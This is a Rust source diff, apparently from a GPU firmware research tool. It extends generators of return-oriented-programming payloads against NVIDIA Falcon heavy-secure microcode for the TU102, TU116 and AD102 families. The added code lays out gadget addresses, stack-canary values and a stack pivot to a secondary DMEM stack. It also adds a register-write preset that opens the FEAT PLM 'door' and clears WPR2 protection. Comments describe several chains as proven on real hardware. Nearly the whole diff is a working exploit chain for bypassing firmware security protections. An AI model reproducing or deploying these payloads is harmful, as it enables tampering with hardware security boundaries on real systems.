@@ -494,6 +494,16 @@ pub fn synth_ad102(writes: &[(u32, u32)], marker: u32) -> Vec<u8> {
 /// between the entry frame and the DMEM top.
 pub const SIX_MAX_WRITES: usize = 6;
 
+/// The N-stop paradigm's in-window cap: the six-grammar frame chain is
+/// stopped after N writes and the family's own stock handoff terminal
+/// takes the last frame. 4 is the design point (the FEAT PLM door + SS0
+/// + SS1 + the WPR2_HI hygiene write) and the largest chain that leaves
+/// the stock terminal comfortably in-window: the terminal frame sits at
+/// DMEM 0xFF50+0x18(N-1), so N=4 ends the ret at 0xFFB4 (0x4C below the
+/// DMEM top) while N=6 ends it at 0xFFE4 (0x1C, the six-write Cascade's
+/// exact budget). No pivot / no reverse jump is involved.
+pub const FOUR_MAX_WRITES: usize = 4;
+
 /// Pad a write chain to the six frame slots by repeating the last entry
 /// (the kmod batching semantic: the driver "repeats the last entry to
 /// fill" each six-frame launch).
@@ -547,6 +557,58 @@ pub enum SixExit {
     /// dependency, at the cost of trusting 0x7ea4's self-constructed
     /// cleanup argument (r10 = 3 built internally on TU102).
     PlainRetHop,
+    /// The pivot (CMP50 stockflow, field-proven 10w) terminal semantics
+    /// grafted onto frame 6 (2026-12-02): frame 6's pc is the stock
+    /// mailbox publisher 0x1CDD and the planted word at payload 0xF9E0
+    /// (DMEM 0xFFE0) is the pivot's park target 0x7C43. 0x1CDD publishes
+    /// mailbox 0 <- r10 (the writer body exits with r10 = 0, so the
+    /// loader-visible halt witness is mbox0 = 0) and returns through
+    /// [0xFFE0] into the stock terminal ladder, which publishes
+    /// 0x10100 = 0x101 and reaches `exit` @0x7D34 = CPUCTL HALT (the
+    /// interp stubs I/O, so there it spins in the ladder instead). This
+    /// is the pivot's PROVEN terminal pair (mbox0 = 0 + park, attempt12/
+    /// attempt14 GREEN), not the handshake cascade that spun at 0x6521 in
+    /// round #5; the graft itself is FIELD-GREEN 2026-12-02 (round #9).
+    ///
+    /// Frame-budget note: the pivot's full end block (0x5FF pop7 ->
+    /// 0x64EC stack pivot -> 0xD27 PRI cleanup -> 0x1CDD -> 0x7C43)
+    /// cannot be hosted here. Frame 6 sits at DMEM 0xFFC8 and its
+    /// epilogue leaves sp = 0xFFE0; DMEM ends at 0x10000, so the tail owns
+    /// exactly 8 words (0xFFE0..0xFFFC). Both 0x5FF (7 pops + pad + pc)
+    /// and 0xD27's epilogue (6 pops + 8 pad + pc) read their pc at
+    /// sp+0x20 = 0x10000 - one word past the top. The 0x1CDD publisher is
+    /// the deepest stock link that fits without a stack pivot (its return
+    /// pc sits exactly at the entry sp, i.e. 0xFFE0). The 0xD27 PRI
+    /// cleanup is therefore skipped; the mailbox + park pair is what the
+    /// loader's success witness actually observes.
+    StockTail,
+    /// The 0xD27-cleanup fix (2026-12-02, after B' proved the skipped
+    /// PRI cleanup is the GSP-rejection variable): keep the FF38 chain
+    /// for writes 1..5, then ride the LAST WRITE FRAME's pc slot
+    /// (DMEM 0xFFC4, the fifth frame at 0xFFB0) into the pivot's own
+    /// stack-pivot link instead of delivering write 6 in-window:
+    ///
+    ///   write 5 tail -> pc [0xFFC4] = 0x5FF, sp = 0xFFC8
+    ///   0x5FF pop7 frame @0xFFC8: r6 = 0xC100, pc (@0xFFE8) = 0x64EC
+    ///   0x64EC `mov $sp $r6`: sp = DMEM 0xC100, canary [0xC100] vs
+    ///   [0x6140], then `add sp,4; ret` through [0xC104] = 0x5FF
+    ///   secondary block @DMEM 0xC100 (payload 0xBB00): one write unit
+    ///   (the CMP50 stock slot grammar: 0x5FF pop7 with V6 in r0 ->
+    ///   0xCBD token -> 0xCC8 pop4 with A6 in r0 -> 0x1F89 form-args ->
+    ///   the full 0x10AA writer, whose tail pc @0xC158 starts the D27
+    ///   bootstrap), then the pivot's field-proven terminal VERBATIM:
+    ///   0x5FF pop7 -> 0xD27 (the two 0xB9C service writes: D200=0,
+    ///   D100=0x8E18 and D200=0xC2, D100=0x8E08) -> 0xCBD token ->
+    ///   0x1CDD (mbox0 <- r10 = 0) -> 0x7C43 park ladder.
+    ///
+    /// Frame-fit: the in-window tail only has to host the 0x5FF frame
+    /// (9 words, 0xFFC8..0xFFE8) - the pivot's own 0xFFC4/0xFFC8 layout,
+    /// which is field-proven. Everything after the stack pivot lives in
+    /// the free DMEM region at 0xC100 (the CMP50 secondary stack), so the
+    /// D27 frame no longer fights the DMEM top. Write order is preserved:
+    /// writes 1..5 in-window, write 6 (the marker in the real recipe) in
+    /// the secondary unit.
+    StackPivot,
 }
 
 fn synth_six_tu10x(
@@ -601,6 +663,12 @@ fn synth_six_tu10x(
             put(0xF9DC, 0x802F); // frame 6: ret -> plain ret
             put(0xF9E0, exit_pc); // plain-ret pc source: the exit gadget
         }
+        SixExit::StockTail => {
+            unreachable!("StockTail is the TU102 FF38 contract only");
+        }
+        SixExit::StackPivot => {
+            unreachable!("StackPivot is the TU102 FF38 contract only");
+        }
     }
     // slots: write-1 rides the entry pop (r1@FF44=V1, r0@FF48=A1), frames
     // 1..5 carry writes 2..6 in their popped r1/r0 slots (+8/+0xC)
@@ -646,6 +714,242 @@ pub fn synth_six_tu102(writes: &[(u32, u32)]) -> Vec<u8> {
 /// Ported verbatim from tests/recipes6_probe.rs synth_recipes_tu102
 /// (interp-green end to end). Write-1's A/V live IN the entry frame.
 pub fn synth_six_tu102_r3(writes: &[(u32, u32)]) -> Vec<u8> {
+    synth_six_tu102_r3_exit(writes, SixExit::Cascade)
+}
+
+pub fn synth_six_tu102_r3_hop(writes: &[(u32, u32)]) -> Vec<u8> {
+    synth_six_tu102_r3_exit(writes, SixExit::PlainRetHop)
+}
+
+/// TU102 FF38 six-write chain with the pivot's PROVEN stock terminal
+/// (2026-12-02): after write 6, frame 6 routes to the stock mailbox
+/// publisher 0x1CDD (mbox0 <- 0) and parks at 0x7C43. Replaces round
+/// #5's 0x6521 SE/CSB cascade (spun past the canaries) and the
+/// interp-only plain-ret hop with the terminal pair the field-proven
+/// CMP50 stockflow uses. Interp-green, and FIELD-GREEN on the TU106
+/// bench (2026-12-02 round #9): WITNESS-TU10X read back the final
+/// marker pair 0x1488=0xc0de0003 / 0x148c=0xc0de0033 (six writes in
+/// chain order), mbox0=0, and the core halted - the grafted 0x7C43
+/// ladder reached `exit` @0x7D34.
+pub fn synth_six_tu102_r3_stocktail(writes: &[(u32, u32)]) -> Vec<u8> {
+    synth_six_tu102_r3_exit(writes, SixExit::StockTail)
+}
+
+/// TU102 FF38 six-write chain with the FULL pivot terminal (2026-12-02,
+/// after the B' round proved the skipped 0xD27 PRI cleanup is the variable
+/// behind the Windows GSP rejection): writes 1..5 on the field-green FF38
+/// contract, then the pivot's own 0x5FF/0x64EC stack pivot onto the CMP50
+/// secondary stack at DMEM 0xC100, where write 6 is delivered by the stock
+/// slot grammar and the terminal runs VERBATIM: 0x5FF -> 0xD27 (both 0xB9C
+/// service writes) -> 0xCBD -> 0x1CDD (mbox0 = 0) -> 0x7C43 park. Unlike
+/// StockTail the cleanup is complete; unlike the plain pivot the FF38
+/// chain (five in-window writes) is retained. Interp-green 2026-12-02
+/// (six writes in chain order + the four service writes + mbox0 = 0 +
+/// the 0x101 park marker).
+pub fn synth_six_tu102_r3_stackpivot(writes: &[(u32, u32)]) -> Vec<u8> {
+    synth_six_tu102_r3_exit(writes, SixExit::StackPivot)
+}
+
+/// TU102 N-stop four-write paradigm (2026-12-02, the no-pivot design for
+/// families that have neither a stack-pivot carrier nor a reverse jump):
+/// the six-write grammar's FF38-$r3 frame chain, stopped after N = 1..=4
+/// in-window writes, with the pinned golden b0ec9029's own stock handoff
+/// terminal in the last frame:
+///
+///   write N's tail pops the terminal frame (DMEM 0xFF50+0x18(N-1),
+///   = 0xFF98 at N=4) and reads pc = 0x802F (the verified plain ret);
+///   the ret pops 0x7EA4 (the next word) and lands sp = frame+0x1C
+///   (0xFFB4 at N=4), where the stock golden terminal runs:
+///   0xCCB selector-3 PRI cleanup -> 0x1CDD mailbox publish -> 0x7C43
+///   park -> `exit` @0x7D34 = CPUCTL HALT.
+///
+/// No stack pivot, no reverse jump, no secondary stack: the terminal is
+/// the golden's own and the frame chain simply runs out two frames
+/// earlier than the six-write Cascade.
+///
+/// FIELD-RED 2026-12-02 (TU106 1f07, the bench witness payload
+/// 3b0efd47...): the four writes all landed (FEAT_PLM=0xffffffff +
+/// 0x1480/0x1484/0x1488 witnesses), but the 0xCCB selector-3 readback
+/// compare mismatched the held service slot and published mbox0=0x35;
+/// the 0xD27 release writes never ran. The golden's own shift includes
+/// the token prefix that quiesces that slot, so the 0x7EA4 terminal is
+/// not transplantable on its own. The interpreter now models the held
+/// ACR/PRI slots (0x8E0C..=0x8E18 read nonzero until a write-type call
+/// releases them), so this construction replays to the field-consistent
+/// mbox0=0x35 instead of the old false-green 0x1A. Not usable as a
+/// stock-ending 4-write; use the 0x5FF -> 0xD27 pivot tail (TU102) or
+/// reconstruct the token prefix.
+pub fn synth_four_tu102_r3_golden(writes: &[(u32, u32)]) -> Vec<u8> {
+    assert!(
+        !writes.is_empty() && writes.len() <= FOUR_MAX_WRITES,
+        "the four-write grammar takes 1..={} writes (got {})",
+        FOUR_MAX_WRITES,
+        writes.len()
+    );
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = 0x4A7u32.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(
+            o + 4 <= V67_SIZE,
+            "four-tu102 word {off:#x} outside the image"
+        );
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF938, 0x6140); // entry r3 = canary pointer (the $r3 dispatch pop)
+    put(0xF940, writes[0].1); // entry r1 = V1
+    put(0xF944, writes[0].0); // entry r0 = A1
+    put(0xF94C, 0x10B9); // entry pc -> write body
+    let n = writes.len();
+    // Carrier frames: write k+1 rides frame k at DMEM 0xFF50+0x18k.
+    for k in 1..n {
+        let base = 0xF950 + 0x18 * (k as u32 - 1);
+        put(base, 0x6140); // r3 (the body's canary pointer)
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+        put(base + 0x14, 0x10B9); // pc -> the next write body
+    }
+    // Terminal frame: only r3 is live; the writer tail's pc is the plain
+    // ret, and the ret's pc source (the next word) is the golden exit.
+    let s = 0xF950 + 0x18 * (n as u32 - 1);
+    put(s, 0x6140);
+    put(s + 0x14, 0x802F); // verified plain ret
+    put(s + 0x18, 0x7EA4); // golden stock handoff terminal
+    p
+}
+
+/// TU116 N-stop four-write paradigm (2026-12-02): the six-write v3
+/// $r2@FF40 frame chain, stopped after N = 1..=4 writes, with the TU116
+/// stock handoff twin in the last frame - the same terminal the
+/// six-write Cascade uses, translated two 0x18 frames down:
+///
+///   write N's tail pops the terminal frame (0xFF50+0x18(N-1),
+///   = 0xFF98 at N=4) with r0 = 1 and pc = 0x1F89 (the shuffle:
+///   r10 <- r0); the shuffle's $r2 pop reads its pc at +0x10 = 0x7E9A
+///   and the cleanup argument (3) at +0x18; 0x7E9A (r0 <- r10;
+///   lbra 0x7EAA) runs the TU116 cleanup and reaches the TU116 exit.
+///
+/// Geometry: the six-write terminal's proven layout translated by
+/// -0x30; at N=4 the exit runs at sp = 0xFFC4, 0x3C below the DMEM top.
+/// No stack pivot / reverse jump - the 16-series has neither, and this
+/// construction needs neither. Interp green on the TU116_image_dbg +
+/// TU116_sec_plain splice with the 4-write research set: four writes in
+/// order, cleanup ack (0xD100 = 0x18E04 -> 0xD400), mbox0 = 1,
+/// reason=exit. FIELD-UNPROVEN - replay-green only, no TU11x silicon
+/// round yet.
+pub fn synth_four_tu11x(writes: &[(u32, u32)]) -> Vec<u8> {
+    assert!(
+        !writes.is_empty() && writes.len() <= FOUR_MAX_WRITES,
+        "the four-write grammar takes 1..={} writes (got {})",
+        FOUR_MAX_WRITES,
+        writes.len()
+    );
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = 0x4A7u32.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(
+            o + 4 <= V67_SIZE,
+            "four-tu11x word {off:#x} outside the image"
+        );
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF944, writes[0].1); // entry r1 = V1 ($r2 dispatch contract)
+    put(0xF948, writes[0].0); // entry r0 = A1
+    put(0xF94C, 0x10B9); // entry pc -> write body
+    let n = writes.len();
+    // Carrier frames: write k+1 rides frame k at DMEM 0xFF50+0x18k.
+    for k in 1..n {
+        let base = 0xF950 + 0x18 * (k as u32 - 1);
+        put(base, 0x6140); // r3 (the body's canary pointer)
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+        put(base + 0x14, 0x10B9); // pc -> the next write body
+    }
+    // Terminal frame: r0 = 1 is the shuffle argument; the shuffle frame
+    // at +0x18 carries its pc at +0x10 and the cleanup argument at +0x18.
+    let s = 0xF950 + 0x18 * (n as u32 - 1);
+    put(s, 0x6140);
+    put(s + 0xC, 1); // r0 = 1 (the shuffle argument)
+    put(s + 0x14, 0x1F89); // pc -> the shuffle (r10 <- r0)
+    put(s + 0x18 + 0x10, 0x7E9A); // shuffle $r2 pc -> the TU116 exit
+    put(s + 0x18 + 0x18, 3); // cleanup argument
+    p
+}
+
+/// AD102 N-stop four-write paradigm (2026-12-02): the six-write Ada
+/// grammar (writer body 0x257E, $r3 entry at sp=0xFF3C, canary 0x5F50,
+/// frames at 0xFF54+0x18k), stopped after N = 1..=4 writes, with the
+/// stock Ada marker terminal in the last frame:
+///
+///   write N's tail pops the terminal frame (0xFF54+0x18(N-1),
+///   = 0xFF9C at N=4) with r0 = the stock marker 0x67B00001 and
+///   pc = 0x7A02 (r10 <- r0); the gadget's pc source at +0x20 is
+///   0x31B5 (mailbox publish I[0x1000] = marker) and +0x24 is 0x771E
+///   (the stock DMEM scrub + clean exit).
+///
+/// Pure -0x30 translation of the FIELD-PROVEN AD107 six-write terminal
+/// (G614JV, 2026-11-30); at N=4 the exit runs at sp = 0xFFC4, 0x3C below
+/// the DMEM top. No stack pivot / reverse jump is involved. Interp green
+/// on AD102_image_dbg + AD102_sec_plain with the native four-write Ada
+/// chain (WPR_CFG/FBPA/WPR/PLM): four writes in order, mbox0 =
+/// 0x67B00001, reason=exit. FIELD-UNPROVEN as a four-write payload (the
+/// six-write form is field-proven; the native four-write mode is the
+/// separate 44c36b2d grammar).
+pub fn synth_four_ad102(writes: &[(u32, u32)]) -> Vec<u8> {
+    assert!(
+        !writes.is_empty() && writes.len() <= FOUR_MAX_WRITES,
+        "the four-write grammar takes 1..={} writes (got {})",
+        FOUR_MAX_WRITES,
+        writes.len()
+    );
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = AD_FILL.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(
+            o + 4 <= V67_SIZE,
+            "four-ad102 word {off:#x} outside the image"
+        );
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF93C, 0x5F50); // entry r3 = canary pointer (the $r3 dispatch pop)
+    put(0xF944, writes[0].1); // entry r1 = V1
+    put(0xF948, writes[0].0); // entry r0 = A1
+    put(0xF950, 0x257E); // entry pc -> write body
+    let n = writes.len();
+    // Carrier frames: write k+1 rides frame k at DMEM 0xFF54+0x18k.
+    for k in 1..n {
+        let base = 0xF954 + 0x18 * (k as u32 - 1);
+        put(base, 0x5F50); // r3 (the body's canary pointer)
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+        put(base + 0x14, 0x257E); // pc -> the next write body
+    }
+    // Terminal frame: r0 = the stock marker; the marker gadget 0x7A02
+    // (r10 <- r0) reads its pc source at +0x20 and the clean exit at +0x24.
+    let s = 0xF954 + 0x18 * (n as u32 - 1);
+    put(s, 0x5F50);
+    put(s + 0xC, MARKER_AD102); // completion marker (r0)
+    put(s + 0x14, 0x7A02); // pc -> the stock marker gadget
+    put(s + 0x20, 0x31B5); // marker gadget: publish I[0x1000]
+    put(s + 0x24, 0x771E); // HS clean exit
+    p
+}
+
+fn synth_six_tu102_r3_exit(writes: &[(u32, u32)], exit: SixExit) -> Vec<u8> {
     let writes = six_pad(writes);
     let mut p = vec![0u8; V67_SIZE];
     let fill = 0x4A7u32.to_le_bytes();
@@ -667,13 +971,115 @@ pub fn synth_six_tu102_r3(writes: &[(u32, u32)]) -> Vec<u8> {
         put(base, 0x6140); // frame k: r3
         put(base + 0x14, 0x10B9); // frame k: pc -> write body
     }
-    put(0xF9C8, 0x6140); // frame 6: r3
-    put(0xF9D4, 3); // frame 6: r0 = 3 (the 0xccb cleanup argument)
-    put(0xF9DC, 0x6521); // frame 6: ret -> SE/CSB handshake
-    put(0xF9E0, 0x7F27); // cleanup gadget
-    put(0xF9EC, 0x0CCB); // cleanup: final pass
-    put(0xF9F0, 0x7EA4); // HS clean handoff exit
-    for k in 1..6usize {
+    match exit {
+        SixExit::Cascade => {
+            put(0xF9C8, 0x6140); // frame 6: r3
+            put(0xF9D4, 3); // frame 6: r0 = 3 (the 0xccb cleanup argument)
+            put(0xF9DC, 0x6521); // frame 6: ret -> SE/CSB handshake
+            put(0xF9E0, 0x7F27); // cleanup gadget
+            put(0xF9EC, 0x0CCB); // cleanup: final pass
+            put(0xF9F0, 0x7EA4); // HS clean handoff exit
+        }
+        SixExit::PlainRetHop => {
+            // PlainRetHop (2026-12-02, after round #6 proved the six writes
+            // land on silicon): frame 6 -> plain ret (0x802F), the planted
+            // word @F9E0 is the exit pc. The 0x7EA4 exit reads its cleanup
+            // argument from r10 (r0 <- r10, r10 = 3, lcall 0xccb) - r10 is
+            // whatever the writer body left: the writer's post-write readback
+            // helper (0x8031) returns with r10 = the written VALUE (seen in
+            // the recipes6 probe), so write 6's VALUE must itself be 3 for the
+            // cleanup to receive its argument. Callers that need the hop pad
+            // the chain with (addr, 3) as write 6 (six_pad repeats the last
+            // entry, so pass ..., (x, 3) as the tail).
+            put(0xF9C8, 0x6140); // frame 6: r3
+            put(0xF9DC, 0x802F); // frame 6: ret -> plain ret
+            put(0xF9E0, 0x7EA4); // plain-ret pc source: the exit gadget
+        }
+        SixExit::StockTail => {
+            // Pivot terminal pair (field-proven in the 10w stockflow):
+            // 0x1CDD publishes mailbox 0 <- r10 (the writer body's exit
+            // state leaves r10 = 0) and returns through the pc word at the
+            // entry sp (0xFFE0) into the stock park loop 0x7C43, which
+            // publishes 0x10100 = 0x101 and spins. See SixExit::StockTail
+            // for why the upstream 0x5FF/0xD27 links cannot be hosted in
+            // the 8 words left above sp.
+            put(0xF9C8, 0x6140); // frame 6: r3
+            put(0xF9DC, 0x1CDD); // frame 6: ret -> stock mailbox publisher
+            put(0xF9E0, 0x7C43); // publisher's return pc -> stock park loop
+        }
+        SixExit::StackPivot => {
+            // Writes 1..5 stay on the field-green FF38 contract. The fifth
+            // frame (0xFFB0, popped by write 5's tail) is repurposed as the
+            // pivot entry: its pc slot (DMEM 0xFFC4) holds 0x5FF, exactly
+            // the word the field-proven pivot plants there.
+            put(0xF9C4, 0x5FF); // frame 5: pc -> pop7 (entry sp = 0xFFC8)
+            // 0x5FF frame @DMEM 0xFFC8 (the pivot's proven layout): the
+            // pop7 pops r6..r0 from 0xFFC8..0xFFE0, skips the pad at
+            // 0xFFE4, and reads its pc at 0xFFE8. r6 = the secondary stack
+            // top; r5..r0 are dead (0x64EC rewrites sp before using any).
+            put(0xF9C8, 0xC100); // r6 = the CMP50 secondary stack top
+            put(0xF9E4, 0x4A7); // pad (skipped by the +4 imm)
+            put(0xF9E8, 0x64EC); // `mov $sp $r6` + canary + ret via [0xC104]
+            // Secondary block @DMEM 0xC100 (payload 0xBB00) = the CMP50
+            // stock-slot grammar (trace-verified byte geometry) carrying
+            // write 6, followed by the pivot's own terminal layout:
+            //
+            //   0xC100 canary slot (0x64EC compares it with [0x6140])
+            //   0xC104 0x64EC's ret target (0x5FF)
+            //   0xC108 0x5FF pop7: r0 (@0xC120) = V6, pad, pc (@0xC128)
+            //          = 0xCBD token
+            //   0xC12C 0xCC8 pop4: r0 (@0xC138) = A6, pad, pc (@0xC140)
+            //          = 0x1F89
+            //   0xC144 0x1F96 pop3 (dead), pad, pc (@0xC154) = 0x10AA
+            //          (full writer prologue: its tail frame is its own
+            //          mpush block at 0xC144..0xC150, pad @0xC154 - the
+            //          body's canary store - and pc @0xC158)
+            //   0xC158 writer-tail pc -> 0x5FF D27 bootstrap
+            //   0xC15C 0x5FF pop7 -> 0xD27 with r3 = 0x8E18, r4 = 0x0
+            //          (the second service address = r4 + 0x8E08),
+            //          r2 = 0xC2, pc (@0xC17C)
+            //   0xC180 0xD27 frame (r5..r0, skipped @0xC198, canary
+            //          @0xC19C, pc @0xC1A0 = 0xCBD)
+            //   0xC1A4 0xCBD token (0xCC8 pop4, pad, pc @0xC1B8 = 0x1CDD)
+            //   0xC1BC 0x1CDD return pc = 0x7C43 (and the r0 slot @0xC1C0)
+            //
+            // Every untouched word is the uniform fill (0x4A7), which is
+            // also [0x6140] and thus every canary here.
+            let (a6, v6) = writes[5];
+            put(0xBB00, 0x4A7); // [0xC100] canary slot for 0x64EC
+            put(0xBB04, 0x5FF); // [0xC104] 0x64EC ret target
+            put(0xBB20, v6); // [0xC120] V6 (0x5FF r0)
+            put(0xBB28, 0xCBD); // [0xC128] 0x5FF pc -> token
+            put(0xBB38, a6); // [0xC138] A6 (0xCC8 r0)
+            put(0xBB40, 0x1F89); // [0xC140] token pc -> form-args
+            put(0xBB54, 0x10AA); // [0xC154] form pc -> full writer
+            put(0xBB58, 0x5FF); // [0xC158] writer tail -> D27 bootstrap
+            put(0xBB64, 0); // [0xC164] r4 = 0 (second addr base)
+            put(0xBB68, 0x8E18); // [0xC168] r3 = first service addr
+            put(0xBB6C, 0xC2); // [0xC16C] r2 = second service value
+            put(0xBB70, 0); // [0xC170] r1 = 0 (the <<6 term of addr2)
+            put(0xBB7C, 0xD27); // [0xC17C] bootstrap pc -> cleanup
+            put(0xBB80, 0); // [0xC180] 0xD27 frame r5
+            put(0xBB84, 0); // [0xC184] r4
+            put(0xBB88, 0); // [0xC188] r3
+            put(0xBB8C, 0); // [0xC18C] r2
+            put(0xBB90, 0); // [0xC190] r1
+            put(0xBB94, 0); // [0xC194] r0 pop -> token r10 (the published mbox0 value)
+            put(0xBB9C, 0x4A7); // [0xC19C] 0xD27 canary slot
+            put(0xBBA0, 0xCBD); // [0xC1A0] 0xD27 pc -> token
+            put(0xBBA4, 0); // [0xC1A4] token frame r3
+            put(0xBBA8, 0); // [0xC1A8] r2
+            put(0xBBAC, 0); // [0xC1AC] r1
+            put(0xBBB0, 0); // [0xC1B0] token frame r0 (popped after r10 is set)
+            put(0xBBB8, 0x1CDD); // [0xC1B8] token pc -> publisher
+            put(0xBBBC, 0x7C43); // [0xC1BC] publisher return pc -> park
+        }
+    }
+    // In-window A/V slots: writes 2..k ride the five 0x18-stride frames.
+    // StackPivot keeps only four of them (write 6 moves to the secondary
+    // unit); every other exit uses all five.
+    let in_window_frames = if exit == SixExit::StackPivot { 4 } else { 5 };
+    for k in 1..=in_window_frames {
         let base = 0xF950 + 0x18 * (k as u32 - 1);
         put(base + 8, writes[k].1); // r1 = V_{k+1}
         put(base + 0xC, writes[k].0); // r0 = A_{k+1}
@@ -1166,7 +1572,9 @@ pub fn synth_pivot_writes(writes: &[(u32, u32)]) -> Vec<u8> {
 /// sha256 2036fd08...): SS1 arm, WPR2 HI clear + LO restore to the stock
 /// cold value, SEC2 unprotect x2, five SW_SCRATCH depth markers
 /// (0xC0DE0001-5 @0x1488-0x1498) - and deliberately NO FEAT relock tail:
-/// the door-open form both driver stacks accepted on the TU106 bench.
+/// the door-open form the legacy driver stack accepted in-system on the
+/// TU106 bench (attempt8; attempt7 GSP-ON was handoff-only, 2026-12-02
+/// evidence-level correction - not a system-level GSP acceptance).
 /// The FEAT PLM open + SS0 arm ride in the fixed window prefix.
 pub const PIVOT_TENW_NOCLOSE: [(u32, u32); 10] = [
     (0x40966C, 0x0000_0008),
@@ -1344,6 +1752,25 @@ pub fn preset_ss(family: &str) -> Option<Vec<(u32, u32)>> {
             (0x009a_0148, 0xffff_ffff),
             (0x001f_a7c4, 0xffff_ffff),
             (0x0082_3804, 0xffff_ffff),
+        ]),
+        _ => None,
+    }
+}
+
+/// Gate preset "four": the N-stop paradigm's 4-write research set - the
+/// FEAT PLM door (the 1-write unlock), SS0 + SS1 (the rate fields; SS0
+/// is the one-write eight-field budget), and the WPR2_HI handoff
+/// hygiene clear. This is the chain the 16/40-series can carry without
+/// the pivot: 4 executions leave the stock terminal 0x4C below the DMEM
+/// top. The plain `ss` preset is the 2-write functional minimum
+/// (door + WPR2_HI); this one exists for research, not for unlocking.
+pub fn preset_four(family: &str) -> Option<Vec<(u32, u32)>> {
+    match family {
+        "tu102" | "tu11x" => Some(vec![
+            (0x0040_9650, 0xffff_ffff),
+            (0x0040_9664, 0x8888_8888),
+            (0x0040_966c, 0x8),
+            (0x001f_a828, 0),
         ]),
         _ => None,
     }
@@ -1665,10 +2092,10 @@ mod tests {
 
     #[test]
     fn pivot_10w_noclose_reproduces_the_field_artifact() {
-        // sha256 2036fd08... = the H: payload that passed BOTH driver stacks
-        // on the TU106 bench (attempt7 GSP-ON, attempt8 legacy GSP-OFF,
-        // docs/evidence/tu106-1f07/pivot-attempts/) - the no-close form,
-        // pinned as a generator golden.
+        // sha256 2036fd08... = the H: payload accepted by the legacy driver
+        // stack in-system on the TU106 bench (attempt8; attempt7 GSP-ON was
+        // handoff-only - 2026-12-02 evidence-level correction), the no-close
+        // form, pinned as a generator golden.
         let p = synth_pivot_10w_noclose();
         assert_eq!(p.len(), V67_SIZE);
         assert_eq!(
